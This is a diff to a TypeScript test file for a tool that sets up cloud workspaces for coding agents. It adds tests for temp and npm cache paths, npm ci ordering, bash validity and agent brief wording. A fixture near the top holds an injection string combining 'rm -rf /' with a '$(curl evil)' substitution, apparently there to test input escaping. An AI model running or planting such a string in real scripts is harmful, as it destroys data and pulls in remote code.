@@ -4,8 +4,8 @@ import { execFileSync } from 'node:child_process';
 import { chmodSync, mkdirSync, mkdtempSync, readFileSync, writeFileSync } from 'node:fs';
 import { tmpdir } from 'node:os';
 import path from 'node:path';
-import { CLOUD_SKILLS, PLUGIN_DIR, PLUGIN_REPO, PreworkInputError, contextJson, describeUnpushed, ensureToolsScript, isDeniedSkill, outboxReadScript, parseOutboxRead, parseUnpushed, pluginRefreshScript, preworkScript, skillsInstallScript, unpushedScript } from './prework.ts';
-import { shellLine } from './session.ts';
+import { BOX_ENV, BOX_NPM_CACHE, BOX_TMPDIR, CLOUD_SKILLS, boxEnvScript, npmCiScript, PLUGIN_DIR, PLUGIN_REPO, PreworkInputError, contextJson, describeUnpushed, ensureToolsScript, isDeniedSkill, outboxReadScript, parseOutboxRead, parseUnpushed, pluginRefreshScript, preworkScript, skillsInstallScript, unpushedScript } from './prework.ts';
+import { CLOUD_FOOTER, cloudWorkerFooter, shellLine } from './session.ts';
 
 const ok = { repo: 'makerdock/shephrd', branch: 'feat/docs-tweak-1a2b', base: 'main', brief: "Fix it'; rm -rf / #\n$(curl evil)" };
 
@@ -143,6 +143,8 @@ test('no box script ever rm -rf an empty variable, $HOME, ~ or /', async () => {
     skillsInstallScript: [],
     ensureToolsScript: [],
     ensureNomacScript: [],
+    boxEnvScript: [],
+    npmCiScript: [],
     envWriteScript: ['SOME_KEY', 'value'],
     manifestScript: ['/data/work/shephrd/out.png', '/data/work/shephrd', 200],
     boxPromptScript: ['hello'],
@@ -245,4 +247,40 @@ test('prework installs the NoMac CLI only for a box that was given its Secret', 
   const script = preworkScript({ ...ok, nomac: true });
   assert.match(script, /command -v nomac/);
   assert.ok(!/NOMAC_API_KEY/.test(script));
+});
+
+test('the box env keeps TMPDIR and the npm cache off the small /tmp tmpfs', () => {
+  assert.deepEqual(BOX_ENV, { TMPDIR: '/data/tmp', npm_config_cache: '/data/npm-cache' });
+  const s = boxEnvScript();
+  assert.match(s, /mkdir -p '\/data\/tmp' '\/data\/npm-cache'/);
+  assert.match(s, /export TMPDIR='\/data\/tmp'/);
+  assert.match(s, /export npm_config_cache='\/data\/npm-cache'/);
+  assert.match(s, /\.bashrc/);
+});
+
+test('prework sets the env, then runs npm ci with it before the agent starts', () => {
+  const s = preworkScript(ok);
+  const env = s.indexOf('box-env.sh');
+  const ci = s.indexOf('npm ci');
+  const tmux = s.indexOf('tmux new-session');
+  assert.ok(env > 0 && env < s.indexOf('git clone'), 'env is exported before any clone or install');
+  assert.ok(ci > s.indexOf("git switch --quiet -c") && ci < tmux, 'npm ci runs on the checked-out branch, before the agent');
+  assert.match(s, new RegExp(`-e TMPDIR=${BOX_TMPDIR} -e npm_config_cache=${BOX_NPM_CACHE}`));
+  assert.match(npmCiScript(), /package-lock\.json/);
+  assert.match(s, /JSON\.parse\(process\.argv\[2\]\)/);
+});
+
+test('the env and npm ci script parts are valid bash and export the env', () => {
+  const home = mkdtempSync(path.join(tmpdir(), 'boxenv-'));
+  const script = boxEnvScript().replaceAll(BOX_TMPDIR, path.join(home, 'tmp')).replaceAll(BOX_NPM_CACHE, path.join(home, 'npm'));
+  const out = execFileSync('bash', ['-c', `${script}echo "$TMPDIR $npm_config_cache"`], { env: { ...process.env, HOME: home }, encoding: 'utf8' });
+  assert.equal(out.trim(), `${path.join(home, 'tmp')} ${path.join(home, 'npm')}`);
+  execFileSync('bash', ['-n'], { input: npmCiScript() });
+  // a second run adds nothing to .bashrc
+  execFileSync('bash', ['-c', script], { env: { ...process.env, HOME: home } });
+  assert.equal(readFileSync(path.join(home, '.bashrc'), 'utf8').match(/box-env\.sh/g)?.length, 2);
+});
+
+test('both briefs tell the agent to check df /tmp when lint shows missing tsc or 0-byte files', () => {
+  for (const f of [CLOUD_FOOTER, cloudWorkerFooter('p', 'main')]) assert.match(f, /missing tsc or 0-byte package files, check `df \/tmp` first/);
 });
